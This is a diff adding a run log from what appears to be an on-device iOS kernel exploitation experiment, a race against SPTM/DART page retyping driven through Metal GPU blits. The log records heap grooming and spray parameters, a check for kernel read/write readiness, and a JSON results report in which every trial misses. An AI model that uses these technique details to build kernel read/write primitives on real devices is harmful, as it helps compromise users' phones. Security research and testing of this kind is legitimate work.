@@ -1,0 +1,72 @@
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+krwprep — kernel-memory readiness (diagnostic only)
+  target proof: CLOSED until a controlled address change is observed
+  kread backend: NONE
+  kwrite backend: NONE
+race — §4C/§6 campaign on-device (iterations 2, rounds 1, mode maphold)
+  trace file: /private/var/mobile/Containers/Data/Application/29BDB0A1-FED9-44CF-B2D7-F73193ECDE9D/tmp/race_debug.log
+  fire path: metal-blit-agx — preflight OK (formation maphold)
+  🧠 exploit core: 2 trials × 1 rounds, variant W, dart-id 0x04, sid 0 (retype page types 11/17/35/37)
+     trigger: metal-blit-agx — hardware_measurement: true
+     formation[0]: maphold volatile kr=0 old=0; maphold pre=512MB RECLAIMED; maphold spray=512; maphold: pre released churn=4x64 pressure=512MB
+     formation[1]: src-post: intact
+     formation[2]: maphold volatile kr=0 old=0; maphold pre=512MB RECLAIMED; maphold spray=512; maphold: pre released churn=4x64 pressure=512MB
+     formation[3]: src-post: intact
+     formation[4]: maphold volatile kr=0 old=0; maphold pre=1280MB RECLAIMED; maphold spray=512; maphold: pre released churn=4x64 pressure=512MB
+     formation[5]: src-post: intact
+     formation[6]: maphold volatile kr=0 old=0; maphold pre=832MB RECLAIMED; maphold spray=512; maphold: pre released churn=4x64 pressure=512MB
+     formation[7]: src-post: intact
+     formation[8]: maphold volatile kr=0 old=0; maphold pre=896MB RECLAIMED; maphold spray=512; maphold: pre released churn=4x64 pressure=512MB
+     formation[9]: src-post: intact
+     formation[10]: maphold volatile kr=0 old=0; maphold pre=896MB RECLAIMED; maphold spray=512; maphold: pre released churn=4x64 pressure=512MB
+     formation[11]: src-post: intact
+     formation[12]: maphold volatile kr=0 old=0; maphold pre=896MB RECLAIMED; maphold spray=512; maphold: pre released churn=4x64 pressure=512MB
+     formation[13]: src-post: intact
+     formation totals: groom 14, decode 0, canary-in-output 0
+     — per-trial log @ delta=0.0 (2 rows) —
+     trial 1: verdict=canary pte_structured=false sleep=8.340002750628628e-07s duration=0.09079479200045171s
+     trial 2: verdict=canary pte_structured=false sleep=8.329998308909126e-07s duration=0.25161599999955797s
+     — per-trial log @ delta=0.05 (2 rows) —
+     trial 1: verdict=canary pte_structured=false sleep=0.0553798340006324s duration=0.1890710419993411s
+     trial 2: verdict=canary pte_structured=false sleep=0.055077708000681014s duration=0.20204679100061185s
+     — per-trial log @ delta=0.1 (2 rows) —
+     trial 1: verdict=canary pte_structured=false sleep=0.1051345420000871s duration=0.2276260420003382s
+     trial 2: verdict=canary pte_structured=false sleep=0.1051156670000637s duration=0.2260904999993727s
+     delta=0.0: hits=0/2 verdicts(canary=2 fault=0 pte=0)
+     delta=0.05: hits=0/2 verdicts(canary=2 fault=0 pte=0)
+     delta=0.1: hits=0/2 verdicts(canary=2 fault=0 pte=0)
+     §4E: no hits yet — write path armed, waiting for pte-structured hit to fire
+  formation[0]: maphold volatile kr=0 old=0; maphold pre=512MB RECLAIMED; maphold spray=512; maphold: pre released churn=4x64 pressure=512MB
+  formation totals: groom-observed 14/14; readout 0 (decode reused canary buffer 0)
+  §4D wide readback: 0 structured page(s) total; peak 0/1 in one trial
+     §4D pages: canary=1 structured=0 other=0 of 1
+  §4D wide readback: 0 structured page(s) total; peak 0/1 in one trial
+     §4D pages: canary=1 structured=0 other=0 of 1
+  race trace tail (24 lines @ /private/var/mobile/Containers/Data/Application/29BDB0A1-FED9-44CF-B2D7-F73193ECDE9D/tmp/race_debug.log):
+     2026-11-11T03:19:42.831Z diag: lock begin
+     2026-11-11T03:19:42.831Z diag: lock ok
+     2026-11-11T03:19:42.832Z diag: base ok
+     2026-11-11T03:19:42.832Z diag: cmp ok state=intact
+     2026-11-11T03:19:42.833Z diag: unlock ok
+     2026-11-11T03:19:42.833Z fireRead: src-post intact
+     2026-11-11T03:19:42.834Z §4D pages: canary=1 structured=0 other=0 of 1
+     2026-11-11T03:19:42.836Z capture begin mode=maphold
+     2026-11-11T03:19:42.837Z capture done (prime blit ok)
+     2026-11-11T03:19:42.838Z freeGroom begin
+     2026-11-11T03:19:42.874Z maphold: volatile set kr=0 old=0
+     2026-11-11T03:19:42.940Z maphold: surface reclaimed after 896MB
+     2026-11-11T03:19:42.942Z maphold: spray=512 pre=896MB
+     2026-11-11T03:19:42.950Z freeGroom done: maphold volatile kr=0 old=0; maphold pre=896MB RECLAIMED; maphold spray=512; maphold: pre released pressure=512MB
+     2026-11-11T03:19:43.055Z fireRead: blit2 begin
+     2026-11-11T03:19:43.058Z fireRead: blit2 ok
+     2026-11-11T03:19:43.058Z fireRead: getBytes ok len=16384
+     2026-11-11T03:19:43.059Z diag: lock begin
+     2026-11-11T03:19:43.059Z diag: lock ok
+     2026-11-11T03:19:43.060Z diag: base ok
+     2026-11-11T03:19:43.061Z diag: cmp ok state=intact
+     2026-11-11T03:19:43.062Z diag: unlock ok
+     2026-11-11T03:19:43.063Z fireRead: src-post intact
+     2026-11-11T03:19:43.063Z §4D pages: canary=1 structured=0 other=0 of 1
+  report json (3668 bytes): {"configuration":{"client":"metal-blit-agx","dart_id":4,"iterations":2,"iterations_per_round":2,"master_seed":539365410,"protect_access_delays":[0,0.050000000000000003,0.10000000000000001],"round_seeds":[3822717352348413688],"rounds":1,"sid":0,"variant":"W"},"experiment":"hardware-sptm-dart-retype-race","hardware_measurement":true,"results":{"delta=0.0":{"hit_rate":0,"hits":0,"iterations":2,"iterations_to_first_hit":null,"observed_pas":[],"pte_verdicts":0,"round_hit_rates":[0],"round_spread":{"max":0,"median":0,"min":0,"population_stdev":0},"verdict_counts":{"canary":2,"fault":0,"pte":0}},"delta=0.1":{"hit_rate":0,"hits":0,"iterations":2,"iterations_to_first_hit":null,"observed_pas":[],"pte_verdicts":0,"round_hit_rates":[0],"round_spread":{"max":0,"median":0,"min":0,"population_stdev":0},"verdict_counts":{"canary":2,"fault":0,"pte":0}},"delta=0.05":{"hit_rate":0,"hits":0,"iterations":2,"iterations_to_first_hit":null,"observed_pas":[],"pte_verdicts":0,"round_hit_rates":[0],"round_spread":{"max":0,"median":0,"min":0,"population_stdev":0},"verdict_counts":{"canary":2,"fault":0,"pte":0}}},"schema_version":2,"security_property":"A page marked protected is unreachable by non-secure DMA, including during retype transitions.","separate_primitive_required":"A valid physical-address\/DART-handle leak and a DMA-capable client are required; this model supplies neither.","synthetic":false,"trials":{"delta=0.0":[{"content_class":"a702e62c0eb432e7","content_len":16384,"delta":0,"note":"","pte_structured":false,"round":1,"sleep_delay":8.3400027506286278e-07,"trial":1,"trial_duration":0.090794792000451707,"trial_in_round":0,"ts_capture":8190.7340710409999,"ts_fire":8190.8183441250003,"ts_groom":8190.818343291,"ts_readback":8190.8248658330003,"verdict":"canary"},{"content_class":"52e398bd85f8dfa3","content_len":16384,"delta":0,"note":"","pte_structured":false,"round":1,"sleep_delay":8.3299983089091256e-07,"trial":2,"trial_duration":0.25161599999955797,"trial_in_round":1,"ts_capture":8190.8284586250002,"ts_fire":8191.0717636660002,"ts_groom":8191.0717628330003,"ts_readback":8191.0800746249997,"verdict":"canary"}],"delta=0.1":[{"content_class":"a702e62c0eb432e7","content_len":16384,"delta":0.10000000000000001,"note":"","pte_structured":false,"round":1,"sleep_delay":0.10513454200008709,"trial":1,"trial_duration":0.2276260420003382,"trial_in_round":0,"ts_capture":8191.479926166,"ts_fire":8191.6982834999999,"ts_groom":8191.5931489579998,"ts_readback":8191.7075522080004,"verdict":"canary"},{"content_class":"52e398bd85f8dfa3","content_len":16384,"delta":0.10000000000000001,"note":"","pte_structured":false,"round":1,"sleep_delay":0.1051156670000637,"trial":2,"trial_duration":0.2260904999993727,"trial_in_round":1,"ts_capture":8191.7107987500003,"ts_fire":8191.9284513330003,"ts_groom":8191.8233356660003,"ts_readback":8191.9368892499997,"verdict":"canary"}],"delta=0.05":[{"content_class":"a702e62c0eb432e7","content_len":16384,"delta":0.050000000000000003,"note":"","pte_structured":false,"round":1,"sleep_delay":0.0553798340006324,"trial":1,"trial_duration":0.18907104199934111,"trial_in_round":0,"ts_capture":8191.0831185830002,"ts_fire":8191.2533701250004,"ts_groom":8191.1979902909998,"ts_readback":8191.2721896249996,"verdict":"canary"},{"content_class":"52e398bd85f8dfa3","content_len":16384,"delta":0.050000000000000003,"note":"","pte_structured":false,"round":1,"sleep_delay":0.055077708000681014,"trial":2,"trial_duration":0.20204679100061185,"trial_in_round":1,"ts_capture":8191.2750483749996,"ts_fire":8191.4667925410004,"ts_groom":8191.4117148329997,"ts_readback":8191.4770951660003,"verdict":"canary"}]},"trigger":"metal-blit-agx"}
+  wall: 1.210s
+race verdict: survival or KERN_SUCCESS is not kread/kwrite
